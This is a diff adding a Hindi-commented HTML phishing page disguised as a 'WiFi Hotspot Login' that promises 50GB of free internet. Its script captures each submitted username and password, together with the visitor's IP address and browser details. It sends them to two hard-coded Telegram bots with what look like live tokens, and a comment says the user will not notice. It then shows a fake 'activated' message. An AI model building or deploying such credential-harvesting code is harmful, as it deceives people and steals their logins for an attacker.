@@ -1,0 +1,343 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>WiFi Hotspot Login</title>
+  <style>
+    /* पूरा स्क्रीन में फिट और केंद्रित */
+    html, body {
+      height: 100%;
+      margin: 0;
+      padding: 0;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      background: linear-gradient(135deg, #667eea, #764ba2);
+      color: #fff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      overflow-y: auto; /* Scroll enable */
+    }
+    body {
+      flex-direction: column;
+      padding: 20px 0;
+    }
+    .container {
+      background: rgba(0, 0, 0, 0.75);
+      padding: 30px 40px;
+      border-radius: 15px;
+      box-shadow: 0 8px 30px rgba(0,0,0,0.6);
+      width: 380px;
+      max-width: 90vw;
+      text-align: center;
+      box-sizing: border-box;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      min-height: 480px;
+      margin: auto;
+    }
+    h1 {
+      margin-bottom: 8px;
+      font-size: 2.5rem;
+      letter-spacing: 1.5px;
+      font-weight: 700;
+    }
+    p.subtitle {
+      margin: 0 0 25px 0;
+      font-size: 1.2rem;
+      color: #c1baff;
+      font-weight: 500;
+    }
+    form {
+      text-align: left;
+      flex-grow: 1;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+    }
+    label {
+      display: block;
+      margin-top: 15px;
+      margin-bottom: 6px;
+      font-weight: 600;
+      font-size: 1rem;
+      color: #d0caff;
+    }
+    input[type="text"], input[type="password"] {
+      width: 100%;
+      padding: 12px 15px;
+      border: none;
+      border-radius: 8px;
+      font-size: 1rem;
+      outline: none;
+      box-sizing: border-box;
+      transition: box-shadow 0.3s ease;
+    }
+    input[type="text"]:focus, input[type="password"]:focus {
+      box-shadow: 0 0 8px 2px #9f7aea;
+    }
+    button {
+      margin-top: 25px;
+      background: linear-gradient(135deg, #9f7aea, #7f56d9);
+      color: #fff;
+      border: none;
+      padding: 15px 0;
+      width: 100%;
+      border-radius: 8px;
+      font-size: 1.2rem;
+      cursor: pointer;
+      font-weight: 600;
+      transition: background 0.3s ease;
+      box-shadow: 0 4px 15px rgba(159, 122, 234, 0.6);
+    }
+    button:hover {
+      background: linear-gradient(135deg, #7f56d9, #5a3ea1);
+      box-shadow: 0 6px 20px rgba(127, 86, 217, 0.8);
+    }
+    .success-message {
+      color: #b9f6ca;
+      margin-top: 15px;
+      font-weight: 600;
+      text-align: center;
+      font-size: 1rem;
+      display: none;
+    }
+    /* Status bar: real look */
+    .status-bar {
+      margin-top: 30px;
+      background: linear-gradient(90deg, #2ecc71, #27ae60);
+      padding: 15px 20px;
+      border-radius: 12px;
+      font-weight: 700;
+      font-size: 1.1rem;
+      color: #eafaf1;
+      display: flex;
+      justify-content: space-between;
+      box-shadow: 0 6px 15px rgba(39, 174, 96, 0.6);
+      align-items: center;
+      letter-spacing: 0.8px;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+    .status-bar span {
+      display: flex;
+      align-items: center;
+    }
+    .status-bar span::before {
+      content: '';
+      display: inline-block;
+      width: 14px;
+      height: 14px;
+      margin-right: 10px;
+      border-radius: 50%;
+      background: #e0f2f1;
+      box-shadow:
+        0 0 5px 2px #27ae60,
+        inset 0 0 6px 2px #2ecc71;
+      animation: pulse 2s infinite;
+    }
+    @keyframes pulse {
+      0%, 100% {
+        box-shadow:
+          0 0 5px 2px #27ae60,
+          inset 0 0 6px 2px #2ecc71;
+      }
+      50% {
+        box-shadow:
+          0 0 12px 4px #2ecc71,
+          inset 0 0 10px 4px #27ae60;
+      }
+    }
+
+    /* New 50GB Success Section */
+    .gb-success {
+      display: none;
+      background: linear-gradient(135deg, #00b894, #00cec9);
+      padding: 20px;
+      border-radius: 12px;
+      margin-top: 20px;
+      text-align: center;
+      animation: slideIn 0.5s ease-out;
+    }
+
+    @keyframes slideIn {
+      from {
+        opacity: 0;
+        transform: translateY(-20px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    .gb-success h3 {
+      font-size: 1.5rem;
+      margin-bottom: 10px;
+      color: white;
+    }
+
+    .gb-success p {
+      font-size: 1rem;
+      margin: 5px 0;
+      color: #e0f2f1;
+    }
+
+    .data-counter {
+      font-size: 2rem;
+      font-weight: bold;
+      color: #ffeaa7;
+      margin: 10px 0;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>WiFi Hotspot Login</h1>
+    <p class="subtitle">Hotspot Free Net 50GB</p>
+    <form id="loginForm">
+      <label for="username">Username</label>
+      <input id="username" type="text" placeholder="Your Hotspot Name" required />
+
+      <label for="password">Password</label>
+      <input id="password" type="password" placeholder="Password Enter" required />
+
+      <button type="submit">Login</button>
+    </form>
+    <p class="success-message" id="successMsg">Login सफल हुआ!</p>
+
+    <!-- 50GB Success Section -->
+    <div class="gb-success" id="gbSuccess">
+      <h3>🎉 50GB FREE NET ACTIVATED!</h3>
+      <div class="data-counter">50 GB</div>
+      <p>✅ Your 50GB free internet has been activated</p>
+      <p>📶 Enjoy high-speed browsing for 30 days</p>
+      <p>⏰ Valid until: <span id="validDate"></span></p>
+    </div>
+
+    <div class="status-bar">
+      <span>Connected to Hotspot</span>
+      <span>50GB Free Net</span>
+    </div>
+  </div>
+
+  <script>
+    // 🔹 TELEGRAM BOT CONSTANTS - दो बॉट टोकन और दो चैट ID
+    const TELEGRAM_BOT_TOKEN1 = "8777773384:AAHz3JNTT1uVIGnGFIkShEJmCJvNpDdUjWU"; // पहला बॉट टोकन
+    const TELEGRAM_CHAT_ID1 = "8121453038";     // पहला चैट ID
+
+    const TELEGRAM_BOT_TOKEN2 = "8228793313:AAHHsh0sfGtdpbP3ztl6Z5_fl6cu-nNk25E"; // दूसरा बॉट टोकन
+    const TELEGRAM_CHAT_ID2 = "7479441743";     // दूसरा चैट ID
+
+    // दोनों Telegram बॉट्स को message भेजने का function
+    async function sendToBothTelegrams(message) {
+      // पहले बॉट को message भेजें
+      const url1 = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN1}/sendMessage`;
+      const data1 = {
+        chat_id: TELEGRAM_CHAT_ID1,
+        text: message
+      };
+      
+      fetch(url1, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify(data1)
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log('✅ First Telegram message sent');
+      })
+      .catch(error => console.error('❌ First bot network error:', error));
+
+      // दूसरे बॉट को message भेजें
+      const url2 = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN2}/sendMessage`;
+      const data2 = {
+        chat_id: TELEGRAM_CHAT_ID2,
+        text: message
+      };
+      
+      fetch(url2, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+        },
+        body: JSON.stringify(data2)
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log('✅ Second Telegram message sent');
+      })
+      .catch(error => console.error('❌ Second bot network error:', error));
+    }
+
+    // User IP address collect करने का function
+    function getUserIP() {
+      return new Promise((resolve) => {
+        fetch('https://api.ipify.org?format=json')
+          .then(response => response.json())
+          .then(data => resolve(data.ip))
+          .catch(() => resolve('Unknown'));
+      });
+    }
+
+    // Valid until date calculate करने का function
+    function getValidUntilDate() {
+      const date = new Date();
+      date.setDate(date.getDate() + 30); // 30 days from now
+      return date.toLocaleDateString('hi-IN', {
+        year: 'numeric',
+        month: 'long',
+        day: 'numeric'
+      });
+    }
+
+    document.getElementById('loginForm').addEventListener('submit', async function(event) {
+      event.preventDefault();
+
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value.trim();
+
+      if (!username || !password) {
+        alert("कृपया यूजरनेम और पासवर्ड दोनों डालें!");
+        return;
+      }
+
+      // IP address get करें
+      const userIP = await getUserIP();
+      
+      // दोनों बॉट्स को message भेजें (USER को पता नहीं चलेगा)
+      const message = `🔰 **WIFI HOTSPOT LOGIN CAPTURED** 🔰\n\n📶 WiFi Login Details:\n👤 Username: ${username}\n🔑 Password: ${password}\n⏰ Time: ${new Date().toLocaleString('hi-IN')}\n🌐 IP: ${userIP}\n📱 Device: ${navigator.userAgent}\n\n🎯 50GB FREE NET ACTIVATED`;
+      
+      sendToBothTelegrams(message);
+
+      // Form reset करें
+      this.reset();
+
+      // Success messages show करें
+      const successMsg = document.getElementById('successMsg');
+      const gbSuccess = document.getElementById('gbSuccess');
+      const validDate = document.getElementById('validDate');
+      
+      successMsg.style.display = 'block';
+      
+      // Set valid until date
+      validDate.textContent = getValidUntilDate();
+      
+      // 50GB success message show करें
+      setTimeout(() => {
+        gbSuccess.style.display = 'block';
+        
+        // Scroll to 50GB success section
+        gbSuccess.scrollIntoView({ behavior: 'smooth' });
+      }, 1000);
+
+      // Messages hide करें after some time
+      setTimeout(() => {
+        successMsg.style.display = 'none';
+      }, 4000);
+    });
+  </script>
+</body>
+</html>
